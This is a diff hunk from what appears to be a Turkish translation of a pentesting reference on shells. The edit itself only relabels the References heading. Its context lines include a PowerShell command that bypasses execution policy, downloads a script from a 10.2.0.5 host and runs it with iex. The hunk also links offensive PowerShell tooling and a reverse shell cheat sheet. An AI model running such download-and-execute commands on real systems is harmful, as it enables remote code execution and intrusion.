@@ -555,7 +555,7 @@ powershell -exec bypass -c "iwr('http://10.2.0.5/powershell_attack.txt')|iex"
 [https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f9](https://gist.github.com/NickTyrer/92344766f1d4d48b15687e5e4bf6f93c)[\
 WinPWN](https://github.com/SecureThisShit/WinPwn) Bazı offensive PS modules ve proxy detection içeren PS konsolu (IEX).<sup>[[25]](#references)</sup>
 
-## References
+## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
 - [1] [Reverse Shell başvuru kartı: PHP, ASP, Netcat, Bash ve Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
 - [2] [Arno0x'in GitHub Gist'leri](https://gist.github.com/Arno0x)
